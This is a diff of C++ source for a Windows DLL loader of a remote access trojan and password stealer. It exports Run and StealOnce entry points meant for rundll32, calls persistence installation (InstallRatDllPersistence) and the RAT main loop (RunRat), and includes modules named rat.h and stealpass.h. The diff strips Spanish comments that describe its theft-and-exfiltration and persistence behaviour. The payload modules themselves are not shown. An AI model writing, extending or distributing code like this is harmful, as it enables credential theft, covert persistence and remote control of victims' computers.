@@ -1,6 +1,4 @@
-// Punto de entrada DLL: rundll32 spark.dll,Run  |  rundll32 spark.dll,StealOnce
-// No auto-arranca en DLL_PROCESS_ATTACH: el host decide llamando a Run/StealOnce.
-#include <windows.h>
+﻿#include <windows.h>
 #include <gdiplus.h>
 #include "modules/rat.h"
 #include "modules/stealpass.h"
@@ -12,7 +10,7 @@ static HANDLE gWorker = nullptr;
 
 static DWORD WINAPI DllWorker(LPVOID) {
     SetRatDllMode(gHmod);
-    bool first = ClaimRatInstance();  // false = ya hay residente
+    bool first = ClaimRatInstance();
 
     ULONG_PTR gpToken = 0;
     Gdiplus::GdiplusStartupInput gpsi;
@@ -22,10 +20,10 @@ static DWORD WINAPI DllWorker(LPVOID) {
 
     if (!first) {
         if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
-        return 0;  // single pass, el hilo muere y Run() retorna
+        return 0;
     }
     InstallRatDllPersistence();
-    RunRat(sys.user, sys.host);  // no retorna
+    RunRat(sys.user, sys.host);
     if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
     return 0;
 }
@@ -37,7 +35,7 @@ extern "C" __declspec(dllexport) void CALLBACK Run(HWND, HINSTANCE, LPSTR, int) 
         WaitForSingleObject(gWorker, INFINITE);
 }
 
-// Una sola pasada de robo+exfil y retorna (no instala persistencia ni reside).
+
 extern "C" __declspec(dllexport) void CALLBACK StealOnce(HWND, HINSTANCE, LPSTR, int) {
     SetRatDllMode(gHmod);
     ULONG_PTR gpToken = 0;
